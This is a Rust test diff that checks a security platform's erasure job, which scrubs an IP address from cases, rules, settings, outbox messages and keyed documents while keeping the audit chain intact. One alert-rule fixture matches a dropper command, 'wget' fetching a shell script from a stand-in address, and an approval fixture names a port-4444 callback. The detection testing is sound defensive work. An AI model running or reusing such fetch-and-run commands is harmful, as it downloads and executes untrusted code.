@@ -138,6 +138,7 @@ async fn postgres_backend() {
     step!("audit_permissions", audit_permissions(&container));
     step!("concurrent_updates", concurrent_updates(port));
     step!("recording_jobs", recording_jobs(&container));
+    step!("erasure_documents", erasure_documents(&container));
     step!("miss_records", miss_records(&container, port));
     step!("outage_is_retryable", outage_is_retryable(&container));
     step!("audit_tamper_detected", audit_tamper(&container));
@@ -708,5 +709,421 @@ async fn recording_jobs(c: &Container) -> R<()> {
         return Err(format!("unnamed: {unnamed:?}"));
     }
     state.close().await;
+    Ok(())
+}
+
+/// An erasure request as `rsh_app`: the documents that name the address are rewritten with
+/// their history, or listed, as on the in-memory store.
+async fn erasure_documents(c: &Container) -> R<()> {
+    use rsh_store::events::MemoryEventStore;
+    use rsh_store::jobs::{Buckets, Jobs, ListedWhy};
+    use rsh_store::state::Entity;
+    use rsh_store::state::model::{
+        Approval, ApprovalStatus, Case, CaseItem, CaseItemKind, CaseStatus, ErasureRequest,
+        ErasureStatus, Persona, RuleKind, SuppressionRule,
+    };
+    use rsh_store::state::{ChangeSet, OutboxInput};
+    const ADDRESS: &str = "203.0.113.5";
+    psql(c, "rsh", "CREATE DATABASE erasure_check")?;
+    let cfg = config(c.host_port, "erasure_check");
+    migrate(&cfg).await.map_err(err("migrate"))?;
+    let env = Arc::new(TestEnv::default());
+    let dyn_env: Arc<dyn Env> = env.clone();
+    let state = PgStateStore::connect(&cfg, dyn_env.clone()).map_err(err("connect"))?;
+    let events = MemoryEventStore::new(dyn_env, Default::default(), 1_000);
+    let policy = Default::default();
+
+    let analyst = User {
+        id: Id::generate(env.as_ref()),
+        username: "analyst".into(),
+        display_name: None,
+        email: None,
+        disabled: false,
+        auth_provider: "local".into(),
+        external_id: Some("analyst".into()),
+    };
+    state.create("a", &analyst).await.map_err(err("user"))?;
+    let case = |title: String, legal_hold| Case {
+        id: Id::generate(env.as_ref()),
+        title,
+        status: CaseStatus::Open,
+        severity: rsh_core::Severity::High,
+        summary: Some(format!("first seen from {ADDRESS}")),
+        assignee: None,
+        legal_hold,
+        closed_at: None,
+        retain_until: None,
+    };
+    let mut open = case(format!("scan from {ADDRESS}"), false);
+    let held = case(format!("incident {ADDRESS}"), true);
+    for row in [&open, &held] {
+        state.create("a", row).await.map_err(err("case"))?;
+    }
+    // A second revision, so that history holds the first.
+    let current = state
+        .get::<Case>(open.id)
+        .await
+        .map_err(err("get"))?
+        .ok_or("no case")?;
+    open.summary = Some("quiet since".into());
+    state
+        .update("a", &open, current.meta.revision)
+        .await
+        .map_err(err("update"))?;
+    let note = CaseItem {
+        id: Id::generate(env.as_ref()),
+        case_id: open.id,
+        item_kind: CaseItemKind::Note,
+        item_ref: "note-1".into(),
+        note: Some(format!("ran nmap, then {ADDRESS} again")),
+        sha256: None,
+        added_by: None,
+    };
+    state.create("a", &note).await.map_err(err("item"))?;
+    let approval = Approval {
+        id: Id::generate(env.as_ref()),
+        action: "egress.allow".into(),
+        subject: ADDRESS.into(),
+        reason: format!("callback to {ADDRESS} seen"),
+        requested_by: analyst.id,
+        status: ApprovalStatus::Pending,
+        decided_by: None,
+        decided_at: None,
+        expires_at: rsh_core::Timestamp::now(env.as_ref()),
+        payload: serde_json::json!({ "target": format!("{ADDRESS}:4444"), "n": 1 }),
+    };
+    state
+        .create("a", &approval)
+        .await
+        .map_err(err("approval"))?;
+    let rule = SuppressionRule {
+        id: Id::generate(env.as_ref()),
+        kind: RuleKind::Suppress,
+        name: format!("ignore {ADDRESS}"),
+        matcher: serde_json::json!({ "filter": { "value": ADDRESS } }),
+        reason: "our scanner 0313.0.0161.05".into(),
+        expires_at: None,
+        created_by: None,
+        enabled: true,
+    };
+    state.create("a", &rule).await.map_err(err("rule"))?;
+    let doc = Setting {
+        id: Id::generate(env.as_ref()),
+        key: "api/report/rpt_1".into(),
+        value: serde_json::json!({
+            "title": format!("Activity of {ADDRESS}"),
+            "subject": ADDRESS,
+            (ADDRESS): { "hits": 3 },
+        }),
+    };
+    state.create("a", &doc).await.map_err(err("setting"))?;
+    let alert_rule = Setting {
+        id: Id::generate(env.as_ref()),
+        key: "api/alert_rule/local.dropper".into(),
+        value: serde_json::json!({ "spec": {
+            "id": "local.dropper",
+            "version": 3,
+            "title": format!("dropper from {ADDRESS}"),
+            "when": { "field": "process.command_line",
+                      "contains": format!("wget http://{ADDRESS}/x.sh") },
+        } }),
+    };
+    state
+        .create("a", &alert_rule)
+        .await
+        .map_err(err("alert rule"))?;
+    let persona = Persona {
+        id: Id::generate(env.as_ref()),
+        name: "fw-edge".into(),
+        description: Some(format!("copied after {ADDRESS} scanned us")),
+        descriptor: serde_json::json!({}),
+    };
+    state.create("a", &persona).await.map_err(err("persona"))?;
+    // Two queued messages, one of them delivered already.
+    let queued = |topic: &str| OutboxInput {
+        topic: topic.into(),
+        key: format!("source:{ADDRESS}"),
+        payload: serde_json::json!({ "title": format!("scan from {ADDRESS}") }),
+    };
+    state
+        .apply(&ChangeSet::new("a").outbox(queued("alert.created")))
+        .await
+        .map_err(err("queue"))?;
+    let claimed = state
+        .claim_outbox("forwarder", 10, Duration::from_secs(60))
+        .await
+        .map_err(err("claim"))?;
+    let seqs: Vec<i64> = claimed.iter().map(|m| m.seq).collect();
+    state
+        .ack_outbox("forwarder", &seqs)
+        .await
+        .map_err(err("ack"))?;
+    state
+        .apply(&ChangeSet::new("a").outbox(queued("alert.updated")))
+        .await
+        .map_err(err("queue"))?;
+    let request = ErasureRequest {
+        id: Id::generate(env.as_ref()),
+        subject: format!("{ADDRESS}/32").parse().map_err(err("subject"))?,
+        requested_by: None,
+        reason: "data subject request".into(),
+        status: ErasureStatus::Pending,
+        report: serde_json::json!({}),
+        completed_at: None,
+    };
+    state.create("a", &request).await.map_err(err("request"))?;
+
+    let jobs = Jobs {
+        events: &events,
+        state: &state,
+        objects: Buckets::new(),
+        policy: &policy,
+        actor: "system:retention",
+    };
+    let report = jobs.erase_source(request.id).await.map_err(err("erase"))?;
+    if report.more {
+        return Err(format!("not finished: {report:?}"));
+    }
+
+    // Rewritten, history included.
+    let case_now = state
+        .get::<Case>(open.id)
+        .await
+        .map_err(err("get case"))?
+        .ok_or("no case")?
+        .record;
+    let history = state
+        .history(Case::TABLE, open.id.uuid())
+        .await
+        .map_err(err("history"))?;
+    if case_now.title != "scan from [erased]"
+        || history.is_empty()
+        || history
+            .iter()
+            .any(|h| h.snapshot.to_string().contains(ADDRESS))
+    {
+        return Err(format!("case: {case_now:?} {history:?}"));
+    }
+    let note_now = state
+        .get::<CaseItem>(note.id)
+        .await
+        .map_err(err("get item"))?
+        .ok_or("no item")?
+        .record;
+    let rule_now = state
+        .get::<SuppressionRule>(rule.id)
+        .await
+        .map_err(err("get rule"))?
+        .ok_or("no rule")?
+        .record;
+    let doc_now = state
+        .get::<Setting>(doc.id)
+        .await
+        .map_err(err("get setting"))?
+        .ok_or("no setting")?
+        .record;
+    let held_now = state
+        .get::<Case>(held.id)
+        .await
+        .map_err(err("get held"))?
+        .ok_or("no held case")?
+        .record;
+    if note_now.note.as_deref() != Some("ran nmap, then [erased] again")
+        || rule_now.reason != "our scanner [erased]"
+        || rule_now.matcher != rule.matcher
+        || doc_now.value["title"] != "Activity of [erased]"
+        || doc_now.value["subject"] != ADDRESS
+        || held_now != held
+    {
+        return Err(format!(
+            "{note_now:?} {rule_now:?} {doc_now:?} {held_now:?}"
+        ));
+    }
+    // A stored rule is as it was, the persona's description is rewritten, and no queued
+    // message, delivered or not, keeps the address.
+    let rule_doc = state
+        .get::<Setting>(alert_rule.id)
+        .await
+        .map_err(err("get alert rule"))?
+        .ok_or("no alert rule")?
+        .record;
+    let persona_now = state
+        .get::<Persona>(persona.id)
+        .await
+        .map_err(err("get persona"))?
+        .ok_or("no persona")?
+        .record;
+    let outbox = psql(
+        c,
+        "erasure_check",
+        "SELECT count(*), count(*) FILTER (WHERE key LIKE '%203.0.113.5%' \
+         OR payload::text LIKE '%203.0.113.5%') FROM outbox",
+    )?;
+    if rule_doc.value != alert_rule.value
+        || persona_now.description.as_deref() != Some("copied after [erased] scanned us")
+        || report.outbox_rewritten != 2
+        || outbox.trim() != "2|0"
+    {
+        return Err(format!(
+            "{rule_doc:?} {persona_now:?} {} rewritten, outbox {outbox}",
+            report.outbox_rewritten
+        ));
+    }
+    // Listed.
+    for (table, field, why) in [
+        ("settings", "value/spec/title", ListedWhy::Value),
+        ("settings", "value/spec/when/contains", ListedWhy::Value),
+        ("approvals", "subject", ListedWhy::Value),
+        ("approvals", "payload/target", ListedWhy::Value),
+        (
+            "suppression_rules",
+            "matcher/filter/value",
+            ListedWhy::Value,
+        ),
+        ("settings", "value/subject", ListedWhy::Value),
+        ("cases", "title", ListedWhy::LegalHold),
+    ] {
+        let found = report
+            .documents_listed
+            .iter()
+            .any(|l| l.table == table && l.field == field && l.why == why);
+        if !found {
+            return Err(format!(
+                "{table} {field} not listed: {:?}",
+                report.documents_listed
+            ));
+        }
+    }
+    erasure_of_much(&state, env.as_ref(), &events).await?;
+    let audit = state.verify_audit().await;
+    state.close().await;
+    let audit = audit.map_err(err("audit chain"))?;
+    if audit.broken.is_some() || audit.checked == 0 {
+        return Err(format!("audit chain: {audit:?}"));
+    }
+    Ok(())
+}
+
+/// A request that lists far more places than an audit record holds, with a field name of
+/// 70,000 bytes, and keyed documents in the same database: completed, with one record of it.
+async fn erasure_of_much(
+    state: &PgStateStore,
+    env: &dyn Env,
+    events: &rsh_store::events::MemoryEventStore,
+) -> R<()> {
+    use rsh_store::actor_state::{CasActorStateStore, PgActorStateStore};
+    use rsh_store::jobs::{Buckets, Jobs, MAX_LISTED};
+    use rsh_store::state::model::{ErasureRequest, ErasureStatus};
+    const ADDRESS: &str = "198.51.100.9";
+    let setting = |key: String, value| Setting {
+        id: Id::generate(env),
+        key,
+        value,
+    };
+    for i in 0..20 {
+        let value: serde_json::Map<String, serde_json::Value> = (0..70)
+            .map(|p| (format!("f{p:03}"), ADDRESS.into()))
+            .collect();
+        let row = setting(format!("api/many/{i:03}"), value.into());
+        state.create("a", &row).await.map_err(err("many"))?;
+    }
+    let long = serde_json::json!({ "outer": { ("k".repeat(70_000)): ADDRESS } });
+    state
+        .create("a", &setting("api/long/one".into(), long))
+        .await
+        .map_err(err("long"))?;
+
+    let actors = PgActorStateStore::from_state_store(state);
+    let documents = [
+        (
+            "rsh-workers/session/0000",
+            serde_json::json!({ "record": { "kind": "session", "body": { "summary": {
+                "session_id": "s-1", "source": { "ip": ADDRESS } } } } }),
+        ),
+        (
+            "rsh-workers/alert/0000",
+            serde_json::json!({ "record": { "kind": "alert", "body": {
+                "title": format!("scan from {ADDRESS}") } } }),
+        ),
+        (
+            "cluster_ops",
+            serde_json::json!({ "note": format!("block {ADDRESS}") }),
+        ),
+    ];
+    for (namespace, document) in &documents {
+        let value = serde_json::to_vec(document).map_err(err("document"))?;
+        actors
+            .compare_and_set(
+                namespace,
+                "much",
+                None,
+                value.into(),
+                Some(Duration::from_secs(86_400)),
+            )
+            .await
+            .map_err(err("keyed"))?;
+    }
+    let request = ErasureRequest {
+        id: Id::generate(env),
+        subject: format!("{ADDRESS}/32").parse().map_err(err("subject"))?,
+        requested_by: None,
+        reason: "data subject request".into(),
+        status: ErasureStatus::Pending,
+        report: serde_json::json!({}),
+        completed_at: None,
+    };
+    state.create("a", &request).await.map_err(err("request"))?;
+    let policy = Default::default();
+    let jobs = Jobs {
+        events,
+        state,
+        objects: Buckets::new().keyed(&actors),
+        policy: &policy,
+        actor: "system:retention",
+    };
+    let report = jobs.erase_source(request.id).await.map_err(err("erase"))?;
+    if report.more
+        || report.documents_listed.len() != MAX_LISTED
+        || report.documents_listed_total < 1_401
+        || !report.keyed_searched
+        || (report.keyed_deleted, report.keyed_rewritten) != (1, 1)
+    {
+        return Err(format!(
+            "listed {} of {}, keyed {} {} {}, more {}",
+            report.documents_listed.len(),
+            report.documents_listed_total,
+            report.keyed_searched,
+            report.keyed_deleted,
+            report.keyed_rewritten,
+            report.more
+        ));
+    }
+    let stored = state
+        .get::<ErasureRequest>(request.id)
+        .await
+        .map_err(err("get request"))?
+        .ok_or("no request")?
+        .record;
+    if stored.status != ErasureStatus::Completed {
+        return Err(format!("status {:?}", stored.status));
+    }
+    let id = request.id.to_string();
+    let mut after = 0;
+    let mut executed = Vec::new();
+    loop {
+        let page = state
+            .audit_records(after, 1_000)
+            .await
+            .map_err(err("audit"))?;
+        let Some(last) = page.last() else { break };
+        after = last.seq;
+        executed.extend(
+            page.into_iter()
+                .filter(|r| r.action == "erasure.execute" && r.subject_id == id),
+        );
+    }
+    if executed.len() != 1 || executed.iter().any(|r| r.details.len() > 64 * 1024) {
+        return Err(format!("{} records of the run", executed.len()));
+    }
     Ok(())
 }
